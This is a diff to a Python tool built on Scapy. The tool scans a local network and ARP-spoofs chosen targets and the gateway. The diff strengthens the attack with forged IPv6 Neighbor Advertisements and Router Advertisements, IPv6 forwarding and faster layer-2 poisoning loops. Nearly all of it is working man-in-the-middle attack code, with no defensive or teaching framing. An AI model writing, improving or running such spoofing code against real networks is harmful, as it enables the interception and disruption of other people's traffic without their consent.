@@ -2,10 +2,14 @@
 import os
 import sys
 import time
+import socket
 import signal
 import threading
 import argparse
-from scapy.all import ARP, Ether, srp, send, conf
+from scapy.all import (
+    ARP, Ether, srp, send, sendp, conf, IPv6, ICMPv6ND_NA, ICMPv6ND_RA,
+    ICMPv6NDOptDstLLAddr, ICMPv6NDOptSrcLLAddr, get_if_hwaddr,
+)
 from colorama import Fore, Style, init
 
 # Initialize colorama for beautiful terminal output
@@ -334,6 +338,10 @@ class NetController:
         self.gateway_ip = self.get_gateway_ip()
         self.interface = conf.iface
         self.local_ip = self.get_local_ip()
+        try:
+            self.real_mac = get_if_hwaddr(self.interface)
+        except Exception:
+            self.real_mac = "00:11:22:33:44:55"
         self.targets = []
         self.poison_threads = {}
         self.is_running = True
@@ -369,13 +377,18 @@ class NetController:
         return None
 
     def toggle_ip_forwarding(self, enable=False):
-        """Enable or disable IP forwarding on Linux"""
+        """Enable or disable IPv4/IPv6 forwarding on Linux"""
         value = "1" if enable else "0"
-        try:
-            with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
-                f.write(value)
-        except Exception as e:
-            print(f"{Fore.RED}[!] Failed to toggle IP forwarding: {e}")
+        for path in (
+            "/proc/sys/net/ipv4/ip_forward",
+            "/proc/sys/net/ipv6/conf/all/forwarding",
+            f"/proc/sys/net/ipv6/conf/{self.interface}/forwarding",
+        ):
+            try:
+                with open(path, "w") as f:
+                    f.write(value)
+            except Exception:
+                pass
 
     def scan_network(self):
         """Scan local subnet for devices"""
@@ -397,26 +410,67 @@ class NetController:
         return devices
 
     def spoof(self, target_ip, target_mac, gateway_ip, gateway_mac):
-        """Send forged ARP packets to target and gateway"""
-        # Tell target I am the gateway
-        packet_target = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=gateway_ip)
-        # Tell gateway I am the target
-        packet_gateway = ARP(op=2, pdst=gateway_ip, hwdst=gateway_mac, psrc=target_ip)
-        
+        """Send forged ARP/NDP packets to target and gateway."""
+        real_mac = self.real_mac
+        packet_target = Ether(dst=target_mac, src=real_mac)/ARP(
+            op=2, pdst=target_ip, hwdst=target_mac, psrc=gateway_ip, hwsrc=real_mac
+        )
+        packet_gateway = Ether(dst=gateway_mac, src=real_mac)/ARP(
+            op=2, pdst=gateway_ip, hwdst=gateway_mac, psrc=target_ip, hwsrc=real_mac
+        )
+        v6_packets = []
+        try:
+            import subprocess
+            out = subprocess.run(
+                ["ip", "-6", "route", "show", "default"],
+                capture_output=True, text=True, timeout=2
+            ).stdout
+            gw6 = None
+            for line in out.splitlines():
+                parts = line.split()
+                if "via" in parts:
+                    gw6 = parts[parts.index("via") + 1]
+                    break
+            if not gw6 and gateway_mac:
+                b = [int(x, 16) for x in gateway_mac.split(":")]
+                b[0] ^= 0x02
+                gw6 = "fe80::%02x%02x:%02xff:fe%02x:%02x%02x" % (
+                    b[0], b[1], b[2], b[3], b[4], b[5]
+                )
+            if gw6:
+                v6_packets.append(
+                    Ether(dst=target_mac, src=real_mac)/IPv6(src=gw6, dst="ff02::1")/
+                    ICMPv6ND_NA(tgt=gw6, R=1, S=1, O=1)/ICMPv6NDOptDstLLAddr(lladdr=real_mac)
+                )
+                v6_packets.append(
+                    Ether(dst=target_mac, src=real_mac)/IPv6(src=gw6, dst="ff02::1")/
+                    ICMPv6ND_RA(chlim=255, M=0, O=0, routerlifetime=0)/
+                    ICMPv6NDOptSrcLLAddr(lladdr=real_mac)
+                )
+        except Exception:
+            pass
+
         while self.is_running and target_ip in self.targets:
-            send(packet_target, verbose=False)
-            send(packet_gateway, verbose=False)
-            time.sleep(2)
+            try:
+                sendp(packet_target, count=2, inter=0.005, verbose=False)
+                sendp(packet_gateway, count=2, inter=0.005, verbose=False)
+                for pkt in v6_packets:
+                    sendp(pkt, verbose=False)
+                time.sleep(0.3)
+            except Exception:
+                time.sleep(0.2)
 
     def restore(self, target_ip, target_mac, gateway_ip, gateway_mac):
         """Restore valid ARP tables"""
         print(f"{Fore.YELLOW}[*] Restoring ARP for {target_ip}...")
-        # Tell target the real gateway MAC
-        packet_target = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=gateway_ip, hwsrc=gateway_mac)
-        # Tell gateway the real target MAC
-        packet_gateway = ARP(op=2, pdst=gateway_ip, hwdst=gateway_mac, psrc=target_ip, hwsrc=target_mac)
-        send(packet_target, count=5, verbose=False)
-        send(packet_gateway, count=5, verbose=False)
+        packet_target = Ether(dst=target_mac, src=gateway_mac)/ARP(
+            op=2, pdst=target_ip, hwdst=target_mac, psrc=gateway_ip, hwsrc=gateway_mac
+        )
+        packet_gateway = Ether(dst=gateway_mac, src=target_mac)/ARP(
+            op=2, pdst=gateway_ip, hwdst=gateway_mac, psrc=target_ip, hwsrc=target_mac
+        )
+        sendp(packet_target, count=7, inter=0.01, verbose=False)
+        sendp(packet_gateway, count=7, inter=0.01, verbose=False)
 
     def run(self):
         if not self.gateway_ip:
@@ -461,7 +515,7 @@ class NetController:
                 print(f"{Fore.RED}[!] No valid targets selected.")
                 return
             
-            if targets[0]['ip'] == self.gateway_ip or targets[0]['ip'] == self.local_ip:
+            if any(t['ip'] in (self.gateway_ip, self.local_ip) for t in targets):
                 print(f"{Fore.RED}[!] Cannot target yourself or the gateway.")
                 return
 
@@ -505,6 +559,5 @@ if __name__ == "__main__":
         print(f"{Fore.RED}[!] This script must be run as root (sudo).")
         sys.exit(1)
         
-    import socket
     controller = NetController()
     controller.run()
